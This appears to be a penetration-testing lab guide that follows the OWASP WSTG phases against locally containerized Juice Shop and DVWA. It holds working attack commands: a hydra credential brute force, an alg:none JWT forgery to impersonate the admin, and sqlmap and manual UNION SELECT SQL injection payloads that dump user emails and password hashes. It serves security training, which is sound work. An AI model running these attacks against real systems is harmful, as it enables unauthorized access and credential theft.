@@ -1,0 +1,657 @@
+Applying the OWASP WSTG Methodology Against Containerized Vulnerable Web Apps (Juice Shop/DVWA) Using Headless ZAP, sqlmap, ffuf and curl
+Overview
+In this lab you play the role of a junior penetration tester hired to perform a structured web security assessment against two deliberately vulnerable web applications running in Docker: OWASP Juice Shop (a modern SPA) and DVWA (a classic PHP app). You will follow the phases of the OWASP Web Security Testing Guide (WSTG):
+• Information Gathering (WSTG-INFO)
+• Configuration & Deployment Management Testing (WSTG-CONF)
+• Authentication Testing (WSTG-ATHN)
+• Session / Token Testing (JWT, WSTG-SESS)
+• Input Validation Testing - SQL Injection (WSTG-INPV)
+• Automated baseline scanning with headless OWASP ZAP (WSTG-automation)
+Everything runs on a single Ubuntu 22.04 server through SSH only. All web UIs are driven with curl, APIs and headless tools - no browser.
+Estimated time: 2.5 - 3 hours.
+Learning Objectives
+By the end of this lab you will be able to:
+1. Stand up isolated vulnerable targets with Docker Compose and confirm reachability from the CLI.
+2. Fingerprint a web stack (WSTG-INFO) with whatweb, nmap, nikto and curl.
+3. Assess TLS and HTTP security configuration (WSTG-CONF) with testssl.sh and header inspection.
+4. Discover hidden content and enumerate credentials (WSTG-ATHN) with ffuf, gobuster and hydra using SecLists.
+5. Analyse and tamper with JWT session tokens (WSTG-SESS) using jwt_tool.
+6. Confirm and exploit SQL injection (WSTG-INPV) with sqlmap and raw curl requests.
+7. Run a repeatable automated baseline scan with headless OWASP ZAP and interpret the report.
+Prerequisites
+• Ubuntu 22.04 LTS, non-root user with passwordless sudo, internet access.
+• Basic Linux shell familiarity (cd, cat, grep, pipes).
+• Basic understanding of HTTP requests/responses and web app concepts.
+Lab Environment Setup
+Step 1 - Update the system and install base packages
+sudo apt-get update
+sudo apt-get install -y curl wget git jq unzip ca-certificates \
+  nmap nikto whatweb hydra python3-venv python3-pip bsdextrautils dnsutils
+Expected (key line):
+... 0 upgraded, N newly installed ...
+Step 2 - Install Docker Engine and Compose plugin
+sudo install -m 0755 -d /etc/apt/keyrings
+curl -fsSL https://download.docker.com/linux/ubuntu/gpg | \
+  sudo gpg --dearmor -o /etc/apt/keyrings/docker.gpg
+sudo chmod a+r /etc/apt/keyrings/docker.gpg
+echo "deb [arch=$(dpkg --print-architecture) signed-by=/etc/apt/keyrings/docker.gpg] \
+https://download.docker.com/linux/ubuntu $(. /etc/os-release && echo "$VERSION_CODENAME") stable" | \
+  sudo tee /etc/apt/sources.list.d/docker.list > /dev/null
+sudo apt-get update
+sudo apt-get install -y docker-ce docker-ce-cli containerd.io docker-buildx-plugin docker-compose-plugin
+sudo usermod -aG docker "$USER"
+To use Docker without re-login in this shell:
+newgrp docker <<'EOF'
+docker version --format 'Client {{.Client.Version}} / Server {{.Server.Version}}'
+EOF
+Expected (example):
+Client 26.x.x / Server 26.x.x
+	If newgrp output is empty, log out and back in, then run docker version.
+Step 3 - Create a working directory and the Compose file
+mkdir -p ~/wstg-lab && cd ~/wstg-lab
+cat <<'EOF' > docker-compose.yml
+services:
+  juiceshop:
+    image: bkimminich/juice-shop:v15.0.0
+    container_name: juiceshop
+    ports:
+      - "127.0.0.1:3000:3000"
+    restart: unless-stopped
+dvwa:
+    image: ghcr.io/digininja/dvwa:latest
+    container_name: dvwa
+    ports:
+      - "127.0.0.1:8080:80"
+    restart: unless-stopped
+EOF
+Bring the stack up:
+cd ~/wstg-lab
+docker compose up -d
+Expected:
+[+] Running 3/3
+ ✔ Network wstg-lab_default  Created
+ ✔ Container juiceshop       Started
+ ✔ Container dvwa            Started
+Juice Shop takes ~30-60 seconds to initialise. Wait for it:
+until curl -s -o /dev/null -w '%{http_code}' http://127.0.0.1:3000/ | grep -q 200; do
+  echo "waiting for juiceshop..."; sleep 5
+done; echo "juiceshop ready"
+Expected (eventually):
+juiceshop ready
+Step 4 - Install the Python tooling in a virtual environment
+cd ~/wstg-lab
+python3 -m venv .venv
+source .venv/bin/activate
+pip install --upgrade pip
+pip install requests==2.32.3 sqlmap==1.8.*
+jwt_tool is not published on PyPI, so install it from its GitHub repository and add a small launcher to the virtual environment. The first real run of jwt_tool only creates its configuration file and exits, so run it once now:
+git clone --depth 1 https://github.com/ticarpi/jwt_tool.git ~/wstg-lab/tools/jwt_tool
+pip install -r ~/wstg-lab/tools/jwt_tool/requirements.txt
+printf '#!/bin/sh\nexec python3 "$HOME/wstg-lab/tools/jwt_tool/jwt_tool.py" "$@"\n' > ~/wstg-lab/.venv/bin/jwt_tool
+chmod +x ~/wstg-lab/.venv/bin/jwt_tool
+jwt_tool eyJhbGciOiJIUzI1NiJ9.e30.x >/dev/null 2>&1 || true
+	sqlmap installed via pip provides the sqlmap command. The launcher above provides jwt_tool.
+Verify:
+sqlmap --version
+jwt_tool --help | head -n 3
+Expected (example):
+1.8.x#stable
+usage: jwt_tool.py [-h] [-b] [-t TARGETURL] [-r REQUEST] [-rt RATE] [-i]
+Step 5 - Install ffuf, gobuster, testssl.sh and SecLists
+# ffuf
+cd /tmp
+FFUF_VER=2.1.0
+wget -q "https://github.com/ffuf/ffuf/releases/download/v${FFUF_VER}/ffuf_${FFUF_VER}_linux_amd64.tar.gz"
+tar xzf "ffuf_${FFUF_VER}_linux_amd64.tar.gz" ffuf
+sudo install -m 0755 ffuf /usr/local/bin/ffuf
+# gobuster
+GOB_VER=3.6.0
+wget -q "https://github.com/OJ/gobuster/releases/download/v${GOB_VER}/gobuster_Linux_x86_64.tar.gz"
+tar xzf gobuster_Linux_x86_64.tar.gz gobuster
+sudo install -m 0755 gobuster /usr/local/bin/gobuster
+# testssl.sh
+cd ~/wstg-lab
+git clone --depth 1 --branch v3.2.1 https://github.com/testssl/testssl.sh.git
+# SecLists (shallow clone; ~1GB, be patient)
+git clone --depth 1 https://github.com/danielmiessler/SecLists.git ~/wstg-lab/SecLists
+Verify:
+ffuf -V
+gobuster version
+ls ~/wstg-lab/SecLists/Discovery/Web-Content/common.txt
+~/wstg-lab/testssl.sh/testssl.sh --version 2>&1 | head -n 2
+Expected (example):
+ffuf version: 2.1.0
+3.6.0
+/home/ubuntu/wstg-lab/SecLists/Discovery/Web-Content/common.txt
+testssl.sh 3.2.1 ...
+Step 6 - Create a findings log
+mkdir -p ~/wstg-lab/findings
+touch ~/wstg-lab/findings/report.md
+echo "# WSTG Assessment Findings" > ~/wstg-lab/findings/report.md
+
+Task 1 - Information Gathering (WSTG-INFO)
+Goal: Fingerprint both targets: web server, framework, technologies, and exposed metadata. Map WSTG-INFO-02 (fingerprint web server) and WSTG-INFO-08 (fingerprint web application framework).
+Step 1 - Port and service discovery with nmap
+cd ~/wstg-lab
+nmap -sT -sV -p 3000,8080 127.0.0.1
+Expected (key lines):
+PORT     STATE SERVICE VERSION
+3000/tcp open  http    ...
+8080/tcp open  http    Apache httpd 2.4.x ((Debian))
+Step 2 - Technology fingerprinting with whatweb
+whatweb -a 3 http://127.0.0.1:3000/ | tee findings/whatweb-juice.txt
+whatweb -a 3 http://127.0.0.1:8080/ | tee findings/whatweb-dvwa.txt
+Expected (key fragments):
+http://127.0.0.1:3000/ [200 OK] ... Express ... HTML5 ...
+http://127.0.0.1:8080/ ... Apache ... PHP ... 302 (redirect to login.php) ...
+Step 3 - Inspect raw headers with curl
+curl -sD - -o /dev/null http://127.0.0.1:3000/ | tee findings/headers-juice.txt
+echo "---"
+curl -sD - -o /dev/null http://127.0.0.1:8080/ | tee findings/headers-dvwa.txt
+Expected (Juice Shop, key lines):
+HTTP/1.1 200 OK
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Feature-Policy: payment 'self'
+...
+Step 4 - Discover client-side metadata (Juice Shop is an SPA with hints)
+curl -s http://127.0.0.1:3000/ | grep -iEo 'version|juice[- ]shop' | head
+curl -s http://127.0.0.1:3000/ftp/ | head -n 20
+The /ftp/ directory in Juice Shop is a deliberately exposed path. Record what you find.
+Step 5 - Record findings
+cat <<'EOF' >> findings/report.md
+## Task 1 - Information Gathering
+- Juice Shop: Node.js / Express SPA on port 3000.
+- DVWA: Apache + PHP on port 8080, redirects to login.php.
+- Exposed path /ftp/ on Juice Shop lists downloadable files.
+EOF
+Verification
+test -s findings/whatweb-juice.txt && \
+grep -qi express findings/whatweb-juice.txt && \
+grep -qi apache findings/whatweb-dvwa.txt && \
+echo "TASK 1 OK"
+Expected:
+TASK 1 OK
+
+Task 2 - Configuration & Deployment Testing (WSTG-CONF)
+Goal: Evaluate HTTP security headers (WSTG-CONF-07) and TLS posture (WSTG-CRYP-01). DVWA is HTTP-only here, so you will set up a TLS front to practise testssl.sh, then audit headers on both apps.
+Step 1 - Audit security headers on both targets
+cd ~/wstg-lab
+for t in "juice:3000" "dvwa:8080"; do
+  name="${t%%:*}"; port="${t##*:}"
+  echo "=== $name ==="
+  curl -sD - -o /dev/null "http://127.0.0.1:${port}/" | \
+    grep -iE 'content-security-policy|strict-transport|x-frame|x-content-type|referrer-policy|permissions-policy' \
+    || echo "(no standard security headers present)"
+done
+Expected (DVWA typically lacks most):
+=== juice ===
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+=== dvwa ===
+(no standard security headers present)
+Note which headers are missing - that is the finding.
+Step 2 - Stand up a TLS reverse proxy to practise testssl.sh
+We front Juice Shop with an nginx container using a self-signed certificate (intentionally weak config, to produce interesting testssl.sh output).
+cd ~/wstg-lab
+mkdir -p tls
+openssl req -x509 -newkey rsa:2048 -nodes \
+  -keyout tls/server.key -out tls/server.crt -days 30 \
+  -subj "/CN=juice.local"
+cat <<'EOF' > tls/nginx.conf
+events {}
+http {
+  server {
+    listen 8443 ssl;
+    server_name juice.local;
+    ssl_certificate     /etc/nginx/certs/server.crt;
+    ssl_certificate_key /etc/nginx/certs/server.key;
+    # Intentionally weak for testing:
+    ssl_protocols TLSv1.2 TLSv1.3;
+    ssl_ciphers 'HIGH:!aNULL:!MD5';
+    location / {
+      proxy_pass http://juiceshop:3000;
+      proxy_set_header Host $host;
+    }
+  }
+}
+EOF
+Run nginx on the same Docker network as the stack:
+NET=$(docker inspect juiceshop -f '{{range $k,$v := .NetworkSettings.Networks}}{{$k}}{{end}}')
+echo "network: $NET"
+docker run -d --name tlsproxy \
+  --network "$NET" \
+  -p 127.0.0.1:8443:8443 \
+  -v ~/wstg-lab/tls/nginx.conf:/etc/nginx/nginx.conf:ro \
+  -v ~/wstg-lab/tls:/etc/nginx/certs:ro \
+  nginx:1.27-alpine
+Verify the proxy answers:
+curl -sk -o /dev/null -w '%{http_code}\n' https://127.0.0.1:8443/
+Expected:
+200
+Step 3 - Run testssl.sh against the TLS endpoint
+cd ~/wstg-lab
+./testssl.sh/testssl.sh --fast --quiet --color 0 https://127.0.0.1:8443 \
+  | tee findings/testssl-juice.txt
+Expected (key lines - your details may vary):
+ TLS 1.2   offered
+ TLS 1.3   offered
+ ...
+ Certificate ... self-signed ...
+Note the self-signed certificate finding.
+Step 4 - Record findings
+cat <<'EOF' >> findings/report.md
+## Task 2 - Configuration & Deployment
+- DVWA is missing CSP, HSTS, Referrer-Policy and Permissions-Policy headers.
+- TLS endpoint uses a self-signed certificate (untrusted).
+EOF
+Verification
+grep -qi 'self-signed' findings/testssl-juice.txt && \
+test -s findings/report.md && \
+echo "TASK 2 OK"
+Expected:
+TASK 2 OK
+
+Task 3 - Content Discovery with ffuf and gobuster (WSTG-CONF-04 / WSTG-INFO-03)
+Goal: Enumerate hidden directories and files on DVWA and Juice Shop.
+Step 1 - Directory brute force on DVWA with gobuster
+cd ~/wstg-lab
+gobuster dir -u http://127.0.0.1:8080/ \
+  -w SecLists/Discovery/Web-Content/common.txt \
+  -t 20 -b 404 -q | tee findings/gobuster-dvwa.txt
+Expected (examples):
+/config               (Status: 403)
+/docs                 (Status: 301)
+/external             (Status: 301)
+/login.php            (Status: 200)
+/setup.php            (Status: 200)
+/vulnerabilities      (Status: 301)
+Step 2 - Targeted file fuzzing with ffuf
+Fuzz for interesting filenames on DVWA, filtering out the login redirect size.
+cd ~/wstg-lab
+ffuf -u http://127.0.0.1:8080/FUZZ \
+  -w SecLists/Discovery/Web-Content/common.txt \
+  -mc 200,301,403 \
+  -o findings/ffuf-dvwa.json -of json 2>/dev/null
+jq -r '.results[] | "\(.status)\t\(.url)"' findings/ffuf-dvwa.json | sort -u | head -n 20
+Expected (examples):
+200	http://127.0.0.1:8080/login.php
+200	http://127.0.0.1:8080/setup.php
+301	http://127.0.0.1:8080/vulnerabilities
+403	http://127.0.0.1:8080/config
+Step 3 - API endpoint discovery on Juice Shop
+Juice Shop exposes a REST API under /rest and /api. Probe known endpoints:
+cd ~/wstg-lab
+for ep in rest/products/search rest/user/whoami api/Users api/Products ftp; do
+  code=$(curl -s -o /dev/null -w '%{http_code}' "http://127.0.0.1:3000/$ep")
+  echo "$code  /$ep"
+done
+Expected:
+200  /rest/products/search
+200  /rest/user/whoami
+200  /api/Users
+200  /api/Products
+200  /ftp
+Step 4 - Record findings
+cat <<'EOF' >> findings/report.md
+## Task 3 - Content Discovery
+- DVWA setup.php and config/ directory exposed (config is 403 but present).
+- Juice Shop REST/API endpoints reachable: /rest/products/search, /api/Users, /api/Products.
+EOF
+Verification
+grep -q '/setup.php' findings/gobuster-dvwa.txt && \
+jq -e '.results | length > 0' findings/ffuf-dvwa.json >/dev/null && \
+echo "TASK 3 OK"
+Expected:
+TASK 3 OK
+
+Task 4 - Authentication Testing with hydra (WSTG-ATHN-03)
+Goal: Test DVWA's login for weak/default credentials via brute force. DVWA requires a CSRF token and session cookie, so you will script that handling.
+Step 1 - Initialise the DVWA database
+DVWA needs its database created once via setup.php.
+cd ~/wstg-lab
+# Grab a session cookie and the setup CSRF token
+curl -s -c findings/dvwa.cookies http://127.0.0.1:8080/setup.php -o /tmp/setup.html
+# Trigger database creation
+curl -s -b findings/dvwa.cookies -c findings/dvwa.cookies \
+  -d "create_db=Create / Reset Database" \
+  http://127.0.0.1:8080/setup.php -o /dev/null
+echo "db init attempted"
+Expected:
+db init attempted
+Step 2 - Obtain login CSRF token and session cookie
+DVWA login uses a user_token hidden field.
+cd ~/wstg-lab
+curl -s -c findings/dvwa.cookies http://127.0.0.1:8080/login.php -o /tmp/login.html
+TOKEN=$(grep -oP "name='user_token' value='\K[0-9a-f]+" /tmp/login.html)
+echo "CSRF token: $TOKEN"
+SESSID=$(grep -oP 'PHPSESSID\s+\K[0-9a-z]+' findings/dvwa.cookies)
+echo "PHPSESSID: $SESSID"
+Expected:
+CSRF token: <32-hex-string>
+PHPSESSID: <alphanumeric>
+Step 3 - Manual single-credential test with curl
+Confirm the login flow works with the known default (admin / password):
+cd ~/wstg-lab
+curl -s -b findings/dvwa.cookies \
+  --data-urlencode "username=admin" \
+  --data-urlencode "password=password" \
+  --data-urlencode "Login=Login" \
+  --data-urlencode "user_token=$TOKEN" \
+  -o /dev/null -w '%{http_code} %{redirect_url}\n' \
+  http://127.0.0.1:8080/login.php
+Expected (success redirects to index):
+302 http://127.0.0.1:8080/index.php
+A failed login would redirect back to login.php.
+Step 4 - Automated brute force with hydra
+Create a small wordlist, then run hydra. Note: DVWA regenerates the CSRF token per request, so we use hydra's http-post-form with the C= cookie-fetch feature which reloads the page to capture a fresh token.
+cd ~/wstg-lab
+cat <<'EOF' > findings/pass.txt
+admin
+letmein
+password
+123456
+root
+EOF
+printf 'admin\n' > findings/user.txt
+hydra -L findings/user.txt -P findings/pass.txt \
+  127.0.0.1 -s 8080 \
+  http-get-form "/login.php:username=^USER^&password=^PASS^&Login=Login&user_token=^CSRF^:S=index.php:C=/login.php:H=Cookie\: PHPSESSID=${SESSID}:F=Login failed" \
+  2>&1 | tee findings/hydra-dvwa.txt
+	C=/login.php tells hydra to GET that page before each attempt; ^CSRF^ is auto-filled from the user_token field. S=index.php marks success when the redirect target appears.
+Expected (key line):
+[8080][http-get-form] host: 127.0.0.1   login: admin   password: password
+1 of 1 target successfully completed, 1 valid password found
+Step 5 - Record findings
+cat <<'EOF' >> findings/report.md
+## Task 4 - Authentication
+- DVWA accepts default credentials admin:password.
+- No account lockout / rate limiting observed during brute force.
+EOF
+Verification
+grep -q 'password: password' findings/hydra-dvwa.txt && \
+echo "TASK 4 OK"
+Expected:
+TASK 4 OK
+
+Task 5 - Session and JWT Token Testing (WSTG-SESS)
+Goal: Log in to Juice Shop, extract the JWT, decode it, and test the classic alg:none / weak-key signature vulnerability with jwt_tool.
+Step 1 - Register and log in to Juice Shop via API
+cd ~/wstg-lab
+EMAIL="tester$RANDOM@lab.local"
+PASS="Password1!"
+# Register
+curl -s -X POST http://127.0.0.1:3000/api/Users/ \
+  -H 'Content-Type: application/json' \
+  -d "{\"email\":\"$EMAIL\",\"password\":\"$PASS\",\"passwordRepeat\":\"$PASS\",\"securityQuestion\":{\"id\":1},\"securityAnswer\":\"x\"}" \
+  -o /dev/null -w 'register: %{http_code}\n'
+# Login
+TOKEN=$(curl -s -X POST http://127.0.0.1:3000/rest/user/login \
+  -H 'Content-Type: application/json' \
+  -d "{\"email\":\"$EMAIL\",\"password\":\"$PASS\"}" | jq -r '.authentication.token')
+echo "JWT length: ${#TOKEN}"
+echo "$TOKEN" > findings/juice.jwt
+Expected:
+register: 201
+JWT length: <several hundred>
+Step 2 - Decode the JWT header and payload
+cd ~/wstg-lab
+decode() { echo "$1" | tr '_-' '/+' | base64 -d 2>/dev/null; }
+HEADER=$(cut -d. -f1 < findings/juice.jwt)
+PAYLOAD=$(cut -d. -f2 < findings/juice.jwt)
+echo "HEADER:";  decode "$HEADER"  | jq .
+echo "PAYLOAD:"; decode "$PAYLOAD" | jq '{data: .data.email, iat, exp}'
+Expected:
+HEADER:
+{
+  "typ": "JWT",
+  "alg": "RS256"
+}
+PAYLOAD:
+{
+  "data": "tester....@lab.local",
+  "iat": ...,
+  "exp": ...
+}
+Juice Shop signs with RS256 but its public key is embedded and it also accepts tokens signed with HS256 using that public key, and the alg:none trick. Let's test.
+Step 3 - Analyse with jwt_tool
+cd ~/wstg-lab
+jwt_tool "$(cat findings/juice.jwt)"
+Expected (key fragment):
+Token header values:
+[+] alg = "RS256"
+...
+Token payload values:
+[+] data = ...
+Step 4 - Forge an admin token with the alg:none attack
+Use jwt_tool's tampering mode to change the email to the admin account and strip the signature (-X a = alg:none exploit).
+cd ~/wstg-lab
+jwt_tool "$(cat findings/juice.jwt)" -X a \
+  -I -pc data -pv '{"id":1,"email":"admin@juice-sh.op"}' \
+  2>&1 | tee findings/jwt-none.txt
+Expected (key fragment):
+[+] alg:none Tampered token:
+eyJ...  (a forged token)
+Extract the forged token and test it:
+cd ~/wstg-lab
+FORGED=$(grep -oP 'eyJ[A-Za-z0-9_\-]+\.eyJ[A-Za-z0-9_\-]+\.?[A-Za-z0-9_\-]*' findings/jwt-none.txt | tail -n1)
+echo "forged: ${FORGED:0:30}..."
+curl -s http://127.0.0.1:3000/rest/user/whoami \
+  -H "Authorization: Bearer $FORGED" | jq .
+Expected (if the server accepts the alg:none token):
+{
+  "user": {
+    "id": ...,
+    "email": "admin@juice-sh.op"
+  }
+}
+	If whoami returns an empty/{} body, the token was rejected - note that as a negative result. The key learning is testing the alg:none acceptance, which is the WSTG-SESS JWT control.
+Step 5 - Record findings
+cat <<'EOF' >> findings/report.md
+## Task 5 - Session / JWT
+- Juice Shop issues RS256 JWT bearer tokens.
+- Tested alg:none signature-stripping tamper; recorded server response for whoami.
+EOF
+Verification
+test -s findings/juice.jwt && \
+grep -q 'alg' findings/jwt-none.txt && \
+echo "TASK 5 OK"
+Expected:
+TASK 5 OK
+
+Task 6 - SQL Injection with sqlmap and curl (WSTG-INPV-05)
+Goal: Confirm and exploit SQL injection in Juice Shop's product search endpoint and dump data.
+Step 1 - Manual confirmation with curl
+Juice Shop's /rest/products/search?q= is injectable. A classic payload closes the query and unions.
+cd ~/wstg-lab
+# Baseline
+curl -s "http://127.0.0.1:3000/rest/products/search?q=apple" | jq '.data | length'
+# Error/boolean probe
+curl -s "http://127.0.0.1:3000/rest/products/search?q=test')--" -o /dev/null -w 'status: %{http_code}\n'
+Expected:
+<some number>
+status: 500   (or 200 depending on payload - anomaly = candidate)
+Step 2 - Automate with sqlmap
+cd ~/wstg-lab
+sqlmap -u "http://127.0.0.1:3000/rest/products/search?q=test" \
+  --batch --level=2 --risk=2 --technique=U \
+  --dbms=sqlite --random-agent \
+  -o findings/ 2>&1 | tee findings/sqlmap-run.txt | tail -n 30
+Expected (key fragments):
+[*] parameter 'q' appears to be ... injectable
+...
+Payload: ... UNION ALL SELECT ...
+[*] back-end DBMS: SQLite
+Step 3 - Enumerate and dump data
+cd ~/wstg-lab
+# List tables
+sqlmap -u "http://127.0.0.1:3000/rest/products/search?q=test" \
+  --batch --dbms=sqlite --tables 2>&1 | tee findings/sqlmap-tables.txt | grep -iE 'Users|Products|table' | head
+# Dump a few user records (email + password hash)
+sqlmap -u "http://127.0.0.1:3000/rest/products/search?q=test" \
+  --batch --dbms=sqlite -T Users -C email,password --dump \
+  2>&1 | tee findings/sqlmap-users.txt | grep -A20 -i 'email' | head -n 25
+Expected (key fragment):
+Database: <default>
+Table: Users
+[... rows ...]
+admin@juice-sh.op | 0192023a7bbd73250516f069df18b500   (an MD5 hash)
+Step 4 - Correlate the dumped hash with a manual UNION query
+Reproduce one data leak with raw curl to demonstrate understanding (Juice Shop's search is a UNION-based injection returning JSON). Construct a payload that extracts the admin email:
+cd ~/wstg-lab
+# Classic Juice Shop SQLi payload closing the LIKE clause then UNION SELECT
+PAYLOAD="qwert')) UNION SELECT id,email,password,'4','5','6','7','8','9' FROM Users--"
+curl -s -G "http://127.0.0.1:3000/rest/products/search" \
+  --data-urlencode "q=$PAYLOAD" | jq -r '.data[]? | "\(.name) | \(.description)"' 2>/dev/null | head
+	Juice Shop versions vary in column count. If this returns nothing, inspect the error with: curl -s -G http://127.0.0.1:3000/rest/products/search --data-urlencode "q=qwert'))--" | jq . and adjust the number of UNION columns to match the error message. This is the intended independent problem-solving step.
+Step 5 - Record findings
+cat <<'EOF' >> findings/report.md
+## Task 6 - SQL Injection
+- /rest/products/search q parameter is UNION-injectable (SQLite backend).
+- Dumped Users table: email + MD5 password hashes retrieved.
+EOF
+Verification
+grep -qi 'injectable' findings/sqlmap-run.txt && \
+grep -qi 'users' findings/sqlmap-tables.txt && \
+echo "TASK 6 OK"
+Expected:
+TASK 6 OK
+
+Task 7 - Automated Baseline Scan with Headless OWASP ZAP
+Goal: Run OWASP ZAP's zap-baseline.py passive scan in a container against Juice Shop and interpret the alert report. This reflects WSTG's guidance on using automated tooling as part of a repeatable methodology.
+Step 1 - Pull the ZAP stable image
+docker pull ghcr.io/zaproxy/zaproxy:stable
+Expected:
+Status: Downloaded newer image for ghcr.io/zaproxy/zaproxy:stable
+Step 2 - Run the baseline scan
+ZAP must reach the target. Because Juice Shop is published on 127.0.0.1, run ZAP on the Docker network and target the container by name.
+cd ~/wstg-lab
+NET=$(docker inspect juiceshop -f '{{range $k,$v := .NetworkSettings.Networks}}{{$k}}{{end}}')
+docker run --rm --network "$NET" \
+  -v "$HOME/wstg-lab/findings:/zap/wrk:rw" \
+  -t ghcr.io/zaproxy/zaproxy:stable \
+  zap-baseline.py -t http://juiceshop:3000 \
+  -r zap-baseline.html -J zap-baseline.json \
+  2>&1 | tee findings/zap-run.txt | tail -n 30
+The scan runs 1-2 minutes. Expected (key tail lines):
+WARN-NEW: Content Security Policy (CSP) Header Not Set ...
+WARN-NEW: Missing Anti-clickjacking Header ...
+FAIL-NEW: 0    WARN-NEW: N ...
+	zap-baseline.py exits non-zero when warnings/failures are found - that is normal and not an error.
+Step 3 - Parse the JSON report with jq
+cd ~/wstg-lab
+jq -r '.site[].alerts[] | "\(.riskdesc)\t\(.name)"' findings/zap-baseline.json \
+  | sort | uniq -c | sort -rn | head -n 15
+Expected (examples):
+   5 Informational (Low)   Timestamp Disclosure - Unix
+   3 Medium (Medium)       Content Security Policy (CSP) Header Not Set
+   2 Low (Medium)          ...
+Step 4 - Record findings and map to WSTG
+cat <<'EOF' >> findings/report.md
+## Task 7 - Automated Baseline (ZAP)
+- Passive scan flagged missing CSP (WSTG-CONF), anti-clickjacking header, and information disclosure.
+- Report saved: findings/zap-baseline.html and findings/zap-baseline.json.
+EOF
+Verification
+test -s findings/zap-baseline.json && \
+jq -e '.site[].alerts | length > 0' findings/zap-baseline.json >/dev/null && \
+echo "TASK 7 OK"
+Expected:
+TASK 7 OK
+
+Troubleshooting
+Symptom	Cause	Fix
+docker: permission denied ... /var/run/docker.sock	Group membership not active in current shell	Run newgrp docker or log out/in; verify with id showing docker.
+curl ... Connection refused on port 3000	Juice Shop still initialising	Wait and re-run the readiness loop in Setup Step 3.
+Juice Shop /ftp/ returns 404	Image version differs	Confirm image tag is v15.0.0; some paths vary by version.
+gobuster all results show same status/size	Target redirects everything to login	Add -b 404 and inspect; use ffuf -fs <size> to filter the redirect body size.
+hydra reports "all passwords tested, 0 valid" but curl login works	CSRF token not refreshed per attempt	Ensure C=/login.php and ^CSRF^ are present in the http-get-form string; confirm PHPSESSID cookie value is current.
+DVWA login always fails	Database not initialised	Re-run Task 4 Step 1 (setup.php create_db).
+sqlmap says "not injectable"	Too-low level/risk or wrong technique	Increase --level=3 --risk=3; drop --technique=U to let it try all; confirm --dbms=sqlite.
+jwt_tool whoami returns {}	Server rejected forged token (patched behaviour)	Record as negative finding; the test itself is the deliverable.
+testssl.sh: command not found	Run from wrong path	Invoke ./testssl.sh/testssl.sh from ~/wstg-lab.
+ZAP cannot reach juiceshop name	Wrong Docker network	Re-derive $NET with the docker inspect command and pass --network "$NET".
+
+Challenge Extension (optional, harder)
+Add WebGoat to the stack and drive one of its lessons entirely headlessly with a Python requests script that maintains the session cookie, solves the "SQL Injection (intro)" assignment by submitting the correct payload, and asserts the lesson-complete flag from the JSON response.
+Starter:
+cat <<'EOF' >> ~/wstg-lab/docker-compose.yml
+  webgoat:
+    image: webgoat/webgoat:v2023.8
+    container_name: webgoat
+    ports:
+      - "127.0.0.1:9090:8080"
+    restart: unless-stopped
+EOF
+cd ~/wstg-lab && docker compose up -d webgoat
+cat <<'EOF' > ~/wstg-lab/challenge.py
+import requests
+BASE = "http://127.0.0.1:9090/WebGoat"
+s = requests.Session()
+# TODO 1: register a user via POST BASE+"/register.mvc" (username,password,matchingPassword,agree)
+# TODO 2: login via POST BASE+"/login" (username,password)
+# TODO 3: submit the SQLi intro assignment payload and read the JSON 'lessonCompleted'
+# EXPECTED: print True when the assignment is solved
+print("implement the TODOs")
+EOF
+Success criterion: your script prints True for lessonCompleted without using a browser.
+
+Validation Checklist
+Run this single script to confirm every task produced its evidence:
+cat <<'EOF' > ~/wstg-lab/validate.sh
+#!/usr/bin/env bash
+cd ~/wstg-lab || exit 1
+pass=0; fail=0
+check(){ if eval "$2"; then echo "PASS - $1"; pass=$((pass+1)); else echo "FAIL - $1"; fail=$((fail+1)); fi; }
+check "Task1 whatweb fingerprint" "grep -qi express findings/whatweb-juice.txt && grep -qi apache findings/whatweb-dvwa.txt"
+check "Task2 testssl self-signed" "grep -qi 'self-signed' findings/testssl-juice.txt"
+check "Task3 content discovery"   "grep -q '/setup.php' findings/gobuster-dvwa.txt && jq -e '.results|length>0' findings/ffuf-dvwa.json >/dev/null"
+check "Task4 hydra cracked creds" "grep -q 'password: password' findings/hydra-dvwa.txt"
+check "Task5 jwt tamper produced" "test -s findings/juice.jwt && grep -q 'alg' findings/jwt-none.txt"
+check "Task6 sqlmap injectable"   "grep -qi injectable findings/sqlmap-run.txt && grep -qi users findings/sqlmap-tables.txt"
+check "Task7 zap report"          "jq -e '.site[].alerts|length>0' findings/zap-baseline.json >/dev/null"
+echo "-----------------------------"
+echo "PASSED: $pass   FAILED: $fail"
+[ "$fail" -eq 0 ] && echo "ALL TASKS VALIDATED"
+EOF
+chmod +x ~/wstg-lab/validate.sh
+~/wstg-lab/validate.sh
+Expected:
+PASS - Task1 whatweb fingerprint
+PASS - Task2 testssl self-signed
+PASS - Task3 content discovery
+PASS - Task4 hydra cracked creds
+PASS - Task5 jwt tamper produced
+PASS - Task6 sqlmap injectable
+PASS - Task7 zap report
+-----------------------------
+PASSED: 7   FAILED: 0
+ALL TASKS VALIDATED
+
+Cleanup
+cd ~/wstg-lab
+docker rm -f tlsproxy 2>/dev/null
+docker compose down
+# Optional: remove images to reclaim disk
+docker rmi bkimminich/juice-shop:v15.0.0 ghcr.io/digininja/dvwa:latest \
+  nginx:1.27-alpine ghcr.io/zaproxy/zaproxy:stable 2>/dev/null
+# Deactivate venv
+deactivate 2>/dev/null
+# Keep findings/ as your report; remove SecLists to reclaim ~1GB if desired:
+# rm -rf ~/wstg-lab/SecLists
+echo "cleanup done"
+Expected:
+cleanup done
+
+Summary and Key Takeaways
+• You executed a structured assessment aligned to the OWASP WSTG phases rather than ad-hoc poking: information gathering, configuration review, authentication, session/token, input validation, and automated baseline scanning.
+• Fingerprinting (whatweb, nmap, curl -D) establishes the attack surface and technology stack before any active test.
+• Configuration testing (testssl.sh, header inspection) catches whole classes of issues (missing CSP/HSTS, weak/self-signed TLS) with no exploitation needed.
+• Content discovery (ffuf, gobuster, SecLists) reveals endpoints the UI never links to - frequently the highest-value finding.
+• Authentication testing with hydra requires handling real-world obstacles: session cookies and per-request CSRF tokens.
+• JWT analysis with jwt_tool demonstrates how session tokens are decoded and how signature-handling flaws (alg:none) are tested.
+• SQL injection was both automated (sqlmap) and reproduced manually (curl UNION), reinforcing that you must understand why a payload works, not just run a tool.
+• Headless ZAP gives a repeatable, scriptable baseline that fits into CI and corroborates manual findings.
+Your findings/report.md plus the generated artefacts (ZAP HTML/JSON, sqlmap dumps, testssl output) form a defensible evidence trail - exactly what a professional WSTG-based engagement is expected to deliver.
